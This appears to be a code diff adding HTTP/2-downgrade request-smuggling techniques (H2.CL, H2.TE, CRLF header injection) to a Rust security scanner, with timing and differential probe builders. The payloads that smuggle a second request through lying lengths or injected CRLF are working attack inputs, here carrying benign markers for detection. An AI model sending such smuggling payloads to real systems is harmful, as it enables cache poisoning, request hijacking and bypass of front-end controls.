@@ -16,6 +16,7 @@
 //! TE.TE, a CL.TE-shaped timing probe whose `Transfer-Encoding` header is
 //! obfuscated so that exactly one server on the path honours it.
 
+use crate::h2::H2Request;
 use crate::request::{clean_get, write_request};
 
 /// A `Transfer-Encoding` obfuscation that one server may honour and another
@@ -73,6 +74,15 @@ pub enum Technique {
     TeCl,
     /// Both support `Transfer-Encoding`; an obfuscated header splits them.
     TeTe(&'static str),
+    /// HTTP/2-downgrade: a lying `content-length` on an HTTP/2 request the
+    /// front-end forwards verbatim to an HTTP/1.1 back-end.
+    H2Cl,
+    /// HTTP/2-downgrade: a forbidden `transfer-encoding` header forwarded on
+    /// downgrade.
+    H2Te,
+    /// HTTP/2-downgrade: CRLF injected into an HTTP/2 header value, which
+    /// splits into extra request lines on downgrade (request splitting).
+    H2Crlf,
 }
 
 impl Technique {
@@ -82,6 +92,9 @@ impl Technique {
             Technique::ClTe => "cl.te".into(),
             Technique::TeCl => "te.cl".into(),
             Technique::TeTe(name) => format!("te.te/{name}"),
+            Technique::H2Cl => "h2.cl".into(),
+            Technique::H2Te => "h2.te".into(),
+            Technique::H2Crlf => "h2.crlf".into(),
         }
     }
 
@@ -90,7 +103,16 @@ impl Technique {
             Technique::ClTe => "CL.TE",
             Technique::TeCl => "TE.CL",
             Technique::TeTe(_) => "TE.TE",
+            Technique::H2Cl => "H2.CL",
+            Technique::H2Te => "H2.TE",
+            Technique::H2Crlf => "H2.CRLF",
         }
+    }
+
+    /// True for the HTTP/2-downgrade techniques, which send HTTP/2 requests
+    /// rather than raw HTTP/1 bytes.
+    pub fn is_h2(&self) -> bool {
+        matches!(self, Technique::H2Cl | Technique::H2Te | Technique::H2Crlf)
     }
 
     /// CWE-444: inconsistent interpretation of HTTP requests.
@@ -107,6 +129,8 @@ impl Technique {
                 .find(|o| o.name == *name)
                 .map(|o| o.lines.iter().map(|l| l.to_string()).collect())
                 .unwrap_or_else(|| vec!["Transfer-Encoding: chunked".into()]),
+            // The HTTP/2 techniques do not use HTTP/1 header lines.
+            Technique::H2Cl | Technique::H2Te | Technique::H2Crlf => Vec::new(),
         }
     }
 
@@ -130,6 +154,8 @@ impl Technique {
                 lines.extend(te);
                 write_request("POST", target, &lines, b"0\r\n\r\nX")
             }
+            // HTTP/2 techniques build an H2Request instead; see h2_timing.
+            Technique::H2Cl | Technique::H2Te | Technique::H2Crlf => clean_get(target, host),
         }
     }
 
@@ -163,6 +189,8 @@ impl Technique {
                 lines.extend(te);
                 write_request("POST", target, &lines, body.as_bytes())
             }
+            // HTTP/2 techniques build H2Requests instead; see h2_differential.
+            Technique::H2Cl | Technique::H2Te | Technique::H2Crlf => clean_get(target, host),
         };
         (attack, victim)
     }
@@ -173,11 +201,139 @@ pub fn clean_victim(host: &str, target: &str) -> Vec<u8> {
     clean_get(target, host)
 }
 
+// HTTP/2-downgrade payloads. A marker in the smuggled request-target
+// (`?__oxs=timing` / `?__oxs=attack`) names the probe for analysis and lets a
+// lab recognise it without decoding HPACK; the random `canary` makes each run
+// distinct. The pseudo-headers stay well-formed so the front-end accepts the
+// request; the smuggling lives in a header the front-end should reject
+// (`content-length` mismatch, `transfer-encoding`) or in CRLF inside a value.
+impl Technique {
+    fn h2_base(
+        &self,
+        method: &str,
+        scheme: &str,
+        host: &str,
+        target: &str,
+    ) -> Vec<(Vec<u8>, Vec<u8>)> {
+        vec![
+            (b":method".to_vec(), method.as_bytes().to_vec()),
+            (b":scheme".to_vec(), scheme.as_bytes().to_vec()),
+            (b":authority".to_vec(), host.as_bytes().to_vec()),
+            (b":path".to_vec(), target.as_bytes().to_vec()),
+        ]
+    }
+
+    /// A clean HTTP/2 `GET`: the baseline and the differential follow-up.
+    pub fn h2_clean(&self, scheme: &str, host: &str, target: &str) -> H2Request {
+        let mut headers = self.h2_base("GET", scheme, host, target);
+        headers.push((b"accept".to_vec(), b"*/*".to_vec()));
+        H2Request {
+            headers,
+            body: Vec::new(),
+        }
+    }
+
+    /// The HTTP/2-downgrade timing probe: on a vulnerable pair the back-end is
+    /// left waiting for body bytes that never arrive, so the stream hangs.
+    pub fn h2_timing(&self, scheme: &str, host: &str, target: &str, canary: &str) -> H2Request {
+        let smuggled_path = format!("/{canary}?__oxs=timing");
+        match self {
+            // content-length: 0, but a DATA body that is the start of a second
+            // request declaring a body that never comes.
+            Technique::H2Cl => {
+                let mut headers = self.h2_base("POST", scheme, host, target);
+                headers.push((b"content-length".to_vec(), b"0".to_vec()));
+                let body = format!(
+                    "GET {smuggled_path} HTTP/1.1\r\nHost: {host}\r\nContent-Length: 30\r\n\r\n"
+                );
+                H2Request {
+                    headers,
+                    body: body.into_bytes(),
+                }
+            }
+            // transfer-encoding: chunked, with a body that is not a valid
+            // terminated chunk stream — the chunk-parsing back-end waits.
+            Technique::H2Te => {
+                let mut headers = self.h2_base("POST", scheme, host, target);
+                headers.push((b"transfer-encoding".to_vec(), b"chunked".to_vec()));
+                let body = format!(
+                    "GET {smuggled_path} HTTP/1.1\r\nHost: {host}\r\nContent-Length: 30\r\n\r\n"
+                );
+                H2Request {
+                    headers,
+                    body: body.into_bytes(),
+                }
+            }
+            // CRLF in a header value injects a Content-Length header and the
+            // start of a second request on downgrade.
+            Technique::H2Crlf => {
+                let mut headers = self.h2_base("GET", scheme, host, target);
+                let value = format!(
+                    "x\r\nContent-Length: 30\r\n\r\nGET {smuggled_path} HTTP/1.1\r\nHost: {host}"
+                );
+                headers.push((b"x-oxs".to_vec(), value.into_bytes()));
+                H2Request {
+                    headers,
+                    body: Vec::new(),
+                }
+            }
+            _ => self.h2_clean(scheme, host, target),
+        }
+    }
+
+    /// The HTTP/2-downgrade differential attack: smuggles a benign request so
+    /// that the scanner's own follow-up draws a different response.
+    pub fn h2_differential(
+        &self,
+        scheme: &str,
+        host: &str,
+        target: &str,
+        canary: &str,
+    ) -> (H2Request, H2Request) {
+        let smuggled_path = format!("/{canary}?__oxs=attack");
+        let attack = match self {
+            Technique::H2Cl => {
+                let mut headers = self.h2_base("POST", scheme, host, target);
+                headers.push((b"content-length".to_vec(), b"0".to_vec()));
+                let body = format!("GET {smuggled_path} HTTP/1.1\r\nHost: {host}\r\nFoo: bar");
+                H2Request {
+                    headers,
+                    body: body.into_bytes(),
+                }
+            }
+            Technique::H2Te => {
+                let mut headers = self.h2_base("POST", scheme, host, target);
+                headers.push((b"transfer-encoding".to_vec(), b"chunked".to_vec()));
+                // A terminated chunk stream carrying the smuggled prefix.
+                let smuggled = format!("GET {smuggled_path} HTTP/1.1\r\nHost: {host}\r\nFoo: ");
+                let body = format!("{:x}\r\n{smuggled}\r\n0\r\n\r\n", smuggled.len());
+                H2Request {
+                    headers,
+                    body: body.into_bytes(),
+                }
+            }
+            Technique::H2Crlf => {
+                let mut headers = self.h2_base("GET", scheme, host, target);
+                let value =
+                    format!("x\r\n\r\nGET {smuggled_path} HTTP/1.1\r\nHost: {host}\r\nFoo: bar");
+                headers.push((b"x-oxs".to_vec(), value.into_bytes()));
+                H2Request {
+                    headers,
+                    body: Vec::new(),
+                }
+            }
+            _ => self.h2_clean(scheme, host, target),
+        };
+        (attack, self.h2_clean(scheme, host, target))
+    }
+}
+
 /// Every technique a scan runs, CL.TE and TE.CL first, then each TE.TE
-/// obfuscation.
+/// obfuscation, then the HTTP/2-downgrade techniques.
 pub fn catalogue() -> Vec<Technique> {
     let mut v = vec![Technique::ClTe, Technique::TeCl];
     v.extend(TE_OBFUSCATIONS.iter().map(|o| Technique::TeTe(o.name)));
+    v.extend([Technique::H2Cl, Technique::H2Te, Technique::H2Crlf]);
     v
 }
 
@@ -192,6 +348,21 @@ pub fn describe(t: &Technique) -> String {
         }
         Technique::TeTe(name) => {
             format!("Both honour Transfer-Encoding; obfuscation {name:?} splits them")
+        }
+        Technique::H2Cl => {
+            "HTTP/2 downgrade: a lying Content-Length on an HTTP/2 request the front-end \
+             forwards to an HTTP/1.1 back-end"
+                .into()
+        }
+        Technique::H2Te => {
+            "HTTP/2 downgrade: a forbidden Transfer-Encoding header forwarded to the \
+             HTTP/1.1 back-end"
+                .into()
+        }
+        Technique::H2Crlf => {
+            "HTTP/2 downgrade: CRLF injected into a header value splits into extra request \
+             lines on downgrade"
+                .into()
         }
     }
 }
